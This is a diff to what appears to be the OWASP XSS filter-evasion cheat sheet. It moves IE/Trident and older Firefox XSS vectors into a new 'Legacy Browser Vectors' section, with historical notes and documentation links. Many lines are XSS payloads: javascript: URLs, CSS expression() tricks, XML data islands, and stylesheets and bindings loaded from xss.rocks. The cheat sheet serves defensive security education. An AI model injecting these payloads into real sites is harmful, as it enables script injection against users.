@@ -220,14 +220,6 @@ This particular variant is partially based on Ozh's protocol resolution bypass b
 
 (Submitted by Łukasz Pilorz)
 
-### Half Open HTML/JavaScript XSS Vector
-
-Unlike Firefox, the IE rendering engine (Trident) doesn't add extra data to your page, but it does allow the `javascript:` directive in images. This is useful as a vector because it doesn't require a close angle bracket. This assumes there is any HTML tag below where you are injecting this XSS vector. Even though there is no close `\>` tag the tags below it will close it. A note: this does mess up the HTML, depending on what HTML is beneath it. It gets around the following network intrusion detection system (NIDS) regex: `/((\\%3D)|(=))\[^\\n\]\*((\\%3C)|\<)\[^\\n\]+((\\%3E)|\>)/` because it doesn't require the end `\>`. As a side note, this was also affective against a real world XSS filter using an open ended `<IFRAME` tag instead of an `<IMG` tag.
-
-```html
-<IMG SRC="`<javascript:alert>`('XSS')"
-```
-
 ### Escaping JavaScript Escapes
 
 If an application is written to output some user information inside of a JavaScript (like the following: `<SCRIPT>var a="$ENV{QUERY\_STRING}";</SCRIPT>`) and you want to inject your own JavaScript into it but the server side application escapes certain quotes, you can circumvent that by escaping their escape character. When this gets injected it will read `<SCRIPT>var a="\\\\";alert('XSS');//";</SCRIPT>` which ends up un-escaping the double quote and causing the XSS vector to fire. The XSS locator uses this method:
@@ -262,30 +254,10 @@ This is a simple XSS vector that closes `<TITLE>` tags, which can encapsulate th
 <BODY BACKGROUND="javascript:alert('XSS')">
 ```
 
-#### IMG Dynsrc
-
-```html
-<IMG DYNSRC="javascript:alert('XSS')">
-```
-
 #### IMG Lowsrc
 
 ```html
 <IMG LOWSRC="javascript:alert('XSS')">
-```
-
-### List-style-image
-
-This esoteric attack focuses on embedding images for bulleted lists. It will only work in the IE rendering engine because of the JavaScript directive. Not a particularly useful XSS vector:
-
-```html
-<STYLE>li {list-style-image: url("javascript:alert('XSS')");}</STYLE><UL><LI>XSS</br>
-```
-
-### VBscript in an Image
-
-```html
-<IMG SRC='vbscript:msgbox("XSS")'>
 ```
 
 ### SVG Object Tag
@@ -453,39 +425,6 @@ to hack Google Desktop. As a side note, you can remove the end `</STYLE>` tag if
 <STYLE>@import'http://xss.rocks/xss.css';</STYLE>
 ```
 
-#### Remote style sheet part 3
-
-This only works in Gecko rendering engines and works by binding an XUL file to the parent page.
-
-```html
-<STYLE>BODY{-moz-binding:url("http://xss.rocks/xssmoz.xml#xss")}</STYLE>
-```
-
-### STYLE Tags that Breaks Up JavaScript for XSS
-
-This XSS at times sends IE into an infinite loop of alerts:
-
-```html
-<STYLE>@im\port'\ja\vasc\ript:alert("XSS")';</STYLE>
-```
-
-### STYLE Attribute that Breaks Up an Expression
-
-```html
-<IMG STYLE="xss:expr/*XSS*/ession(alert('XSS'))">
-```
-
-(Created by Roman Ivanov)
-
-### IMG STYLE with Expressions
-
-This is really a hybrid of the last two XSS vectors, but it really does show how hard STYLE tags can be to parse apart. This can send IE into a loop:
-
-```html
-exp/*<A STYLE='no\xss:noxss("*//*");
-xss:ex/*XSS*//*/*/pression(alert("XSS"))'>
-```
-
 ### STYLE Tag using Background-image
 
 ```html
@@ -497,22 +436,6 @@ xss:ex/*XSS*//*/*/pression(alert("XSS"))'>
 ```html
 <STYLE type="text/css">BODY{background:url("javascript:alert('XSS')")}</STYLE>
 <STYLE type="text/css">BODY{background:url("<javascript:alert>('XSS')")}</STYLE>
-```
-
-### Anonymous HTML with STYLE Attribute
-
-The IE rendering engine doesn't really care if the HTML tag you build exists or not, as long as it starts with an open angle bracket and a letter:
-
-```html
-<XSS STYLE="xss:expression(alert('XSS'))">
-```
-
-### Local htc File
-
-This is a little different than the last two XSS vectors because it uses an .htc file that must be on the same server as the XSS vector. This example file works by pulling in the JavaScript and running it as part of the style attribute:
-
-```html
-<XSS STYLE="behavior: url(xss.htc);">
 ```
 
 ### US-ASCII Encoding
@@ -607,40 +530,6 @@ This has been modified slightly to obfuscate the URL parameter:
 
 (Original vulnerability was found by Renaud Lifchitz as a vulnerability in Hotmail)
 
-#### DIV Background-image Plus Extra Characters
-
-RSnake built a quick XSS fuzzer to detect any erroneous characters that are allowed after the open parenthesis but before the JavaScript directive in IE. These are in decimal but you can include hex and add padding of course. (Any of the following chars can be used: 1-32, 34, 39, 160, 8192-8.13, 12288, 65279):
-
-```html
-<DIV STYLE="background-image: url(javascript:alert('XSS'))">
-```
-
-#### DIV Expression
-
-A variant of this attack was effective against a real-world XSS filter by using a newline between the colon and `expression`:
-
-```html
-<DIV STYLE="width: expression(alert('XSS'));">
-```
-
-### Downlevel-Hidden Block
-
-Only works on the IE rendering engine - Trident. Some websites consider anything inside a comment block to be safe and therefore does not need to be removed, which allows our XSS vector to exist. Or the system might try to add comment tags around something in a vain attempt to render it harmless. As we can see, that probably wouldn't do the job:
-
-```js
-<!--[if gte IE 4]>
-<SCRIPT>alert('XSS');</SCRIPT>
-<![endif]-->
-```
-
-### BASE Tag
-
-(Works on IE in safe mode) This attack needs the `//` to comment out the next characters so you won't get a JavaScript error and your XSS tag will render. Also, this relies on the fact that many websites uses dynamically placed images like `images/image.jpg` rather than full paths. If the path includes a leading forward slash like `/images/image.jpg`, you can remove one slash from this vector (as long as there are two to begin the comment this will work):
-
-```html
-<BASE HREF="javascript:alert('XSS');//">
-```
-
 ### OBJECT Tag
 
 If the system allows objects, you can also inject virus payloads that can infect the users, etc with the APPLET tag. The linked file is actually an HTML file that can contain your XSS:
@@ -658,40 +547,6 @@ This attack only works in Firefox:
 ```
 
 (Thanks to nEUrOO for this one)
-
-### XML Data Island with CDATA Obfuscation
-
-This XSS attack works only in IE:
-
-```html
-<XML ID="xss"><I><B><IMG SRC="javas<!-- -->cript:alert('XSS')"></B></I></XML>
-<SPAN DATASRC="#xss" DATAFLD="B" DATAFORMATAS="HTML"></SPAN>
-```
-
-### Locally hosted XML with embedded JavaScript that is generated using an XML data island
-
-This attack is nearly the same as above, but instead it refers to a locally hosted (on the same server) XML file that will hold your XSS vector. You can see the result here:
-
-```html
-<XML SRC="xsstest.xml" ID=I></XML>
-<SPAN DATASRC=#I DATAFLD=C DATAFORMATAS=HTML></SPAN>
-```
-
-### HTML+TIME in XML
-
-This attack only works in IE and remember that you need to be between HTML and BODY tags for this to work:
-
-```html
-<HTML><BODY>
-<?xml:namespace prefix="t" ns="urn:schemas-microsoft-com:time">
-<?import namespace="t" implementation="#default#time2">
-<t:set attributeName="innerHTML" to="XSS<SCRIPT DEFER>alert("XSS")</SCRIPT>">
-</BODY></HTML>
-```
-
-<!-- textlint-disable terminology -->
-(This is how Grey Magic hacked Hotmail and Yahoo!)
-<!-- textlint-enable terminology -->
 
 ### Assuming you can only fit in a few characters and it filters against `.js`
 
@@ -889,6 +744,167 @@ var title = "This is a regular title";
 ```
 
 As a result, in this example the main flaw is trusting the content_type in the `Share` page without proper encoding or validation. HTTP Parameter Pollution could increase impact of the XSS flaw by promoting it from a reflected XSS to a stored XSS.
+
+## Legacy Browser Vectors
+
+These historical examples rely on features of older Internet Explorer/Trident or Firefox/Gecko engines and document modes. They should not be assumed to work in current mainstream browsers. Microsoft Edge can still use the Trident engine for configured legacy sites in [IE mode](https://learn.microsoft.com/en-us/deployedge/edge-ie-mode), but support for any individual example depends on its document mode and configuration. Modern applications should use the defensive guidance in the [Cross Site Scripting Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html).
+
+Microsoft documents legacy [DYNSRC image attributes](https://learn.microsoft.com/en-us/openspecs/ie_standards/ms-html401e/3c2d4dc2-2b1d-4673-ab29-faae5d6ca314), [CSS expressions](https://learn.microsoft.com/en-us/openspecs/ie_standards/ms-css21e/817246d7-d470-4401-871a-41b97a844d7e), [HTML Component behaviors](https://learn.microsoft.com/en-us/previous-versions/windows/internet-explorer/ie-developer/platform-apis/ff975596%28v%3Dvs.85%29), [XML data islands](https://learn.microsoft.com/en-us/previous-versions/windows/desktop/ms766512%28v%3Dvs.85%29), and [HTML+TIME](https://learn.microsoft.com/en-us/previous-versions/windows/internet-explorer/ie-developer/platform-apis/ms533611%28v%3Dvs.85%29). Mozilla documents the [Firefox 67 restriction of `-moz-binding`](https://developer.mozilla.org/en-US/docs/Mozilla/Firefox/Releases/67).
+
+### Internet Explorer and Trident
+
+#### Half Open HTML/JavaScript XSS Vector
+
+Reported for the old IE/Trident HTML parser; the incomplete image tag relies on following markup to close it.
+
+```html
+<IMG SRC="`<javascript:alert>`('XSS')"
+```
+
+#### IMG Dynsrc
+
+The deprecated `DYNSRC` image attribute was introduced by IE; the JavaScript URL illustrates a historical IE vector.
+
+```html
+<IMG DYNSRC="javascript:alert('XSS')">
+```
+
+#### List-style-image
+
+The original sheet describes this `javascript:` CSS image-URL example as IE-specific.
+
+```html
+<STYLE>li {list-style-image: url("javascript:alert('XSS')");}</STYLE><UL><LI>XSS</br>
+```
+
+#### VBscript in an Image
+
+IE-era `vbscript:` URL handling is not supported as an ordinary feature of modern browsers.
+
+```html
+<IMG SRC='vbscript:msgbox("XSS")'>
+```
+
+#### STYLE Tags that Breaks Up JavaScript for XSS
+
+The original sheet records this obfuscated style sheet variant as causing repeated alerts in old IE.
+
+```html
+<STYLE>@im\port'\ja\vasc\ript:alert("XSS")';</STYLE>
+```
+
+#### STYLE Attribute that Breaks Up an Expression
+
+Obfuscation of the proprietary CSS `expression()` syntax used in old IE document modes.
+
+```html
+<IMG STYLE="xss:expr/*XSS*/ession(alert('XSS'))">
+```
+
+(Created by Roman Ivanov)
+
+#### IMG STYLE with Expressions
+
+An obfuscated old-IE CSS expression variant; the original sheet notes repeated alerts.
+
+```html
+exp/*<A STYLE='no\xss:noxss("*//*");
+xss:ex/*XSS*//*/*/pression(alert("XSS"))'>
+```
+
+#### Anonymous HTML with STYLE Attribute
+
+Old IE parsed proprietary CSS expressions on unknown HTML element names.
+
+```html
+<XSS STYLE="xss:expression(alert('XSS'))">
+```
+
+#### Local htc File
+
+Old IE supported `behavior:` references to HTML Component (`.htc`) files; behavior depends on the referenced component.
+
+```html
+<XSS STYLE="behavior: url(xss.htc);">
+```
+
+#### DIV Background-image Plus Extra Characters
+
+The original sheet describes IE-specific handling of extra characters in a CSS image URL.
+
+```html
+<DIV STYLE="background-image: url(javascript:alert('XSS'))">
+```
+
+#### DIV Expression
+
+An example of proprietary CSS `expression()` syntax in older IE document modes.
+
+```html
+<DIV STYLE="width: expression(alert('XSS'));">
+```
+
+#### Downlevel-Hidden Block
+
+IE conditional comments were interpreted in older Trident document modes.
+
+```js
+<!--[if gte IE 4]>
+<SCRIPT>alert('XSS');</SCRIPT>
+<![endif]-->
+```
+
+#### BASE Tag (historical IE behavior)
+
+The original sheet reports this `javascript:` base-URL behavior for IE; it depends on relative URL resolution and legacy security settings.
+
+```html
+<BASE HREF="javascript:alert('XSS');//">
+```
+
+#### XML Data Island with CDATA Obfuscation
+
+IE-era XML data islands could expose HTML through proprietary data-binding attributes.
+
+```html
+<XML ID="xss"><I><B><IMG SRC="javas<!-- -->cript:alert('XSS')"></B></I></XML>
+<SPAN DATASRC="#xss" DATAFLD="B" DATAFORMATAS="HTML"></SPAN>
+```
+
+#### Locally hosted XML with embedded JavaScript that is generated using an XML data island
+
+A related IE XML data-island example using a same-server XML source.
+
+```html
+<XML SRC="xsstest.xml" ID=I></XML>
+<SPAN DATASRC=#I DATAFLD=C DATAFORMATAS=HTML></SPAN>
+```
+
+#### HTML+TIME in XML
+
+The IE-specific HTML+TIME behavior and namespace are obsolete.
+
+```html
+<HTML><BODY>
+<?xml:namespace prefix="t" ns="urn:schemas-microsoft-com:time">
+<?import namespace="t" implementation="#default#time2">
+<t:set attributeName="innerHTML" to="XSS<SCRIPT DEFER>alert("XSS")</SCRIPT>">
+</BODY></HTML>
+```
+
+<!-- textlint-disable terminology -->
+(This is how Grey Magic hacked Hotmail and Yahoo!)
+<!-- textlint-enable terminology -->
+
+### Older Firefox and Gecko
+
+#### CSS -moz-binding in older Firefox/Gecko
+
+This historical XBL binding technique relied on older Gecko. Firefox 67 restricted `-moz-binding` to privileged browser and user-agent style sheets.
+
+```html
+<STYLE>BODY{-moz-binding:url("http://xss.rocks/xssmoz.xml#xss")}</STYLE>
+```
 
 ## Character Escape Sequences
 
